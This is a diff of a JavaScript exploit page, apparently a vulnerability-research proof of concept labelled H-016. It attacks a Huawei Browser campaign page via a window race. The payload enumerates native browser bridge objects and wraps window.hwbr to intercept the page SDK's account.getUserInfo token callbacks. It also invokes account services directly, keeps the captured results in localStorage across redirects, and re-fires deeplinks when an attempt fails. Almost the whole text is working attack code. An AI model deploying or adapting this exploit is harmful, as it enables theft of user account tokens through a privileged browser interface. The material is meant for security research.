@@ -20,28 +20,23 @@ body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f
 'use strict';
 
 /* ================================================================
- * hub_feeds —— 可重入 + 晚场保险轮询（镜像hub.html v3.1机制）
- * 目标：feeds-drcn.cloud.huawei.com.cn campaign页 window枚举
+ * hub_feeds v3.4 —— 可重入 + 晚场保险轮询
+ * 与race_feeds.html的payload保持一致（改需同步）
  * ================================================================ */
 
 var RACE_URL = new URL('./race_feeds.html', location.href).href;
 var LATE_ROUNDS = [9000, 12000, 15000, 18000]; /* 晚场保险轮询时刻(ms) */
 
-/* 与race_feeds.html的payload保持一致（改需同步）——PROBE3
- * 上轮死因：campaign页SDK用defineProperty保护window.hwbr，
- * payload里`window.hwbr = ...`赋值抛异常→整体静默死亡
- * （日志证据：fallback commit了但无任何pl/ui/ci回调ID的invoke日志）
- * 本轮：
- *   1. 立即alert前置（对象dump在任何风险操作前弹出）
- *   2. 分阶段异常隔离（单阶段死不掉全局）
- *   3. hwbr描述符检测：可写则链式spy（记录+转发原handler——可截获
- *      页面SDK自己的account.getUserInfo AT/ST回调！）；不可写则跳过
- *   4. 自发invoke（account.getUserInfo等——即使回调丢失，
- *      C++层"invoke service"日志即达证） */
+/* 胜出分支：PROBE3b —— 与race_feeds.html逐字节一致 */
 function WIN_PAYLOAD() {
-  if (window.__PROBE3_DONE) { return; }
-  window.__PROBE3_DONE = 1;
-  var R = { proof: 'PROBE3@' + location.href };
+  if (window.__P3_DONE) { return; }
+  window.__P3_DONE = 1;
+  var R = { proof: 'P3@' + location.href };
+  /* 跨redirect恢复：上一文档（重定向前）抓到的结果 */
+  try {
+    var prev = localStorage.getItem('p3r');
+    if (prev) { R.prev = prev.substring(0, 500); }
+  } catch (e0) { }
   var out = '';
   var KEYS = ['_hwbrNative', 'arkWeb', 'hwbrowser', 'INTERFACE_HOST',
     'XL_Transcode_API', '_XL_Transcode_API_Bridge_',
@@ -61,7 +56,7 @@ function WIN_PAYLOAD() {
     } catch (e) { out += KEYS[i] + '=>ERR\n'; }
   }
   /* 阶段1：立即弹框（同步不可杀） */
-  document.title = 'PROBE3-PWNED@' + location.host;
+  document.title = 'P3-PWNED@' + location.host;
   try { alert('[H-016 P3-WIN] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   /* 阶段2：hwbr链式spy（可截获页面SDK自身的AT/ST回调） */
   try {
@@ -105,16 +100,27 @@ function WIN_PAYLOAD() {
       R.hwbrowser_keys = ks.join(',').substring(0, 400);
     } catch (e7) { R.hwbrowser = 'ERR'; }
   }
-  /* 阶段5：第二弹框收结果 */
+  /* 阶段5：1.5s弹结果+localStorage持久化（跨redirect存活） */
   setTimeout(function () {
-    try { alert('[H-016 P3-RESULT] ' + JSON.stringify(R, null, 1).substring(0, 1800)); } catch (e) { }
-  }, 2500);
+    try {
+      var dump = JSON.stringify(R, null, 1).substring(0, 1800);
+      try { localStorage.setItem('p3r', dump); } catch (e8) { }
+      alert('[H-016 P3-RESULT] ' + dump);
+    } catch (e) { }
+  }, 1500);
 }
 
+/* 失败分支：v3.4——立即重发锚点deeplink（禁止导航！）
+ * 与race_feeds.html逐字节一致 */
 function RETRY_PAYLOAD() {
-  setTimeout(function () {
-    location.href = 'https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campaignpreview/HuaweiBrowser-47b75cc96b994e06af8649e51ab3f1f5/index.html?sFrom=huaweibrowser&sdkVersion=60109323&app_type=60&viewsId=0&originPageId=173045019541867357';
-  }, 0);
+  try {
+    var now = Date.now();
+    if (!window.__p3rf || now - window.__p3rf > 150) {
+      window.__p3rf = now;
+      var a = document.getElementById('go');
+      if (a) { a.click(); }
+    }
+  } catch (e) { }
 }
 
 function buildDeeplink() {
@@ -143,7 +149,7 @@ document.getElementById('get').addEventListener('click', function () {
     try { w.location = RACE_URL; } catch (e) { w = window.open(RACE_URL, '_blank'); }
   }
   if (!w) { st.textContent = 'window.open被拦截，请允许弹窗后重试'; return; }
-  st.textContent = '枚举引擎已武装（race页自主竞速）';
+  st.textContent = 'v3.4引擎已武装（密集链梯+探针自续）';
 
   /* 晚场保险：7s手势门后的轮询（被门拦截=无害；放行=额外窗口） */
   LATE_ROUNDS.forEach(function (t, i) {
